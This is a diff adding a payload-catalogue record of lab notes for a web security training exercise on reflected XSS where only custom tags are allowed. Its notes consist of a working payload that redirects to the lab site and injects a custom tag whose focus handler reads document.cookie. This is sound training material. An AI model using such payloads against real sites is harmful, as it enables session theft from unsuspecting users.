@@ -1,0 +1,27 @@
+id: wsa/xss/lab-18/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Xss
+tags:
+- wsa
+- xss
+source_repo: Web-Security-Academy-Series
+source_path: xss/lab-18/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/xss/lab-18/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 8f34b2d1d25ca735d4c16ab8de9ece1f3ef50c693b5586f92588ef15593e21c3
+ingest_hash: 8f34b2d1d25ca735d4c16ab8de9ece1f3ef50c693b5586f92588ef15593e21c3
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  Lab #18 - Reflected XSS into HTML context with all tags blocked except custom ones
+
+  Target Goal - Perform an XSS attack that alerts on document.cookie.
+
+  Analysis:
+
+  <script>
+  location='https://0a7e00f803d7a1b4c03f6c31001b004a.web-security-academy.net?search=<xss+autofocus+tabindex%3d1+onfocus%3dalert(document.cookie)></xss>';
+  </script>
